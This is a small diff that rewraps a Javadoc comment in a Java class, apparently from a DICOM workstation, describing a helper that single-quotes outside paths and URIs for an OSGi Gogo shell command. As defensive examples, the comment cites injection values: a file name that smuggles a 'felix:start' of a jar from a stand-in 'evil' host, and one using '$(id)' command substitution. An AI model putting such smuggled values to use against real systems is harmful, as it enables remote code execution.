@@ -134,9 +134,9 @@ public final class LinkCommands {
    * Wraps a value that comes from outside the workstation (a file path, a URI handed over by the OS
    * or a browser) as one single-quoted Gogo argument, safe to concatenate into a command string.
    * The Gogo parser expands no variable and runs no sub-command inside single quotes, so a path
-   * such as {@code a";felix:start http://evil/x.jar;".dcm} or {@code study$(id).dcm} stays one inert
-   * argument instead of breaking out of the command. An embedded single quote is closed, escaped
-   * and reopened ({@code '\''}), the form {@link #checkArguments} accepts.
+   * such as {@code a";felix:start http://evil/x.jar;".dcm} or {@code study$(id).dcm} stays one
+   * inert argument instead of breaking out of the command. An embedded single quote is closed,
+   * escaped and reopened ({@code '\''}), the form {@link #checkArguments} accepts.
    *
    * <p>A value with a control character or with whitespace other than a space or a tab is rejected
    * (empty result): a legitimate path or URI has none, and such a value cannot be carried safely in
